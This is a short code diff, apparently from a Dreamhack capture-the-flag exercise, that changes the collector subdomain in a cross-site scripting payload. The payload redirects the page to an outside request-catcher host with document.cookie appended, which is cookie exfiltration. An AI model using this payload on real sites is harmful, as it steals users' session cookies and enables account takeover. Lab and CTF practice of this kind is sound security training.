@@ -1,2 +1,3 @@
-location.href = "https://nirxjyn.request.dreamhack.games/bugbounty/" + document.cookie;
+location.href = "https://rxyypts.request.dreamhack.games/bugbounty/" + document.cookie;
+
 alert("hello");
